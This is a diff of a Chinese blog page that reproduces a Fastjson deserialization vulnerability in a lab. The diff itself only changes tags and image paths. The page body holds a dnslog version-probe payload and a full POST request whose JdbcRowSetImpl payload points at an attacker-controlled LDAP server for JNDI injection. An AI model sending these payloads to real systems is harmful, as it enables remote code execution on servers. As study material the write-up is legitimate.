@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,框架漏洞,框架漏洞,反序列化,fastjson," />
+    <meta name="keywords" content="漏洞复现,漏洞复现,反序列化," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+            漏洞复现
           </a>
       </span>
     
@@ -253,9 +253,9 @@
     <div class="markdown-body">
       <p>Fastjson 是一个 Java 库,可以将 Java 对象转换为 JSON 格式,当然它也可以将 JSON 字符串转换为 Java 对象<br>fastjson在解析json的过程中,支持使用@type字段来指定反序列化的类型,并调用该类的set&#x2F;get方法来访问属性,当组件开启了autotype功能并且反序列化不可信数据时,攻击者可以构造数据,</p>
 <p>使目标应用的代码执行流程进入特定类的特定setter或者getter方法中,即可构造出一些恶意利用链。<br>判断是否存在fastjson，修改Content-Type: 类型为application&#x2F;json，填写不规范的json格式数据或者是利用dnslog回显判断</p>
-<p><img src="/images/notes/024/image-20230131235204000.png" alt="image-20230131235204000"></p>
+<p><img src="/images/notes/022/image-20230131235204000.png" alt="image-20230131235204000"></p>
 <p>使用JNDI注入利用工具 : JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar ,服务端启动ldap 或者rmi服务</p>
-<p><img src="/images/notes/024/image-20230131235204001.jpg" alt="image-20230131235204001"></p>
+<p><img src="/images/notes/022/image-20230131235204001.jpg" alt="image-20230131235204001"></p>
 <p>版本探测</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">&#123;</span><br><span class="line">	&quot;@type&quot;: &quot;java.lang.Exception&quot;,</span><br><span class="line">	&quot;@type&quot;: &quot;com.alibaba.fastjson.JSONException&quot;,</span><br><span class="line">	&quot;x&quot;: &#123;</span><br><span class="line">		&quot;@type&quot;: &quot;java.net.InetSocketAddress&quot; &#123;</span><br><span class="line">			&quot;address&quot;: ,</span><br><span class="line">			&quot;val&quot;: &quot;1.zj96tn.ceye.io&quot;</span><br><span class="line">		&#125;</span><br><span class="line">	&#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
@@ -268,9 +268,9 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><span class="line">POST / HTTP/1.1</span><br><span class="line">Host: 123.58.224.8:35016</span><br><span class="line">accept: */*</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.0.0 Safari/537.36</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9,en-GB;q=0.8,en;q=0.7</span><br><span class="line">Connection: close</span><br><span class="line">Content-Type: application/json</span><br><span class="line">Content-Length: 264</span><br><span class="line"></span><br><span class="line">&#123;</span><br><span class="line">    &quot;a&quot;:&#123;</span><br><span class="line">        &quot;@type&quot;:&quot;java.lang.Class&quot;,</span><br><span class="line">        &quot;val&quot;:&quot;com.sun.rowset.JdbcRowSetImpl&quot;</span><br><span class="line">    &#125;,</span><br><span class="line">    &quot;b&quot;:&#123;</span><br><span class="line">        &quot;@type&quot;:&quot;com.sun.rowset.JdbcRowSetImpl&quot;,</span><br><span class="line">        &quot;dataSourceName&quot;:&quot;ldap://xxx.xxx.xxx:1389/vcfaw7&quot;,</span><br><span class="line">        &quot;autoCommit&quot;:true</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
 <p>发送数据包</p>
-<p><img src="/images/notes/024/image-20230131235204002.png" alt="image-20230131235204002"></p>
+<p><img src="/images/notes/022/image-20230131235204002.png" alt="image-20230131235204002"></p>
 <p>dnslog 收到请求</p>
-<p><img src="/images/notes/024/image-20230131235204003.png" alt="image-20230131235204003"></p>
+<p><img src="/images/notes/022/image-20230131235204003.png" alt="image-20230131235204003"></p>
 
     </div>
   </div>
@@ -311,20 +311,14 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/">
-              #框架漏洞
+            <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+              #漏洞复现
             </a>
           </span>
           
           <span class="span--tag">
             <a href="/tags/%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/">
               #反序列化
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/fastjson/">
-              #fastjson
             </a>
           </span>
           
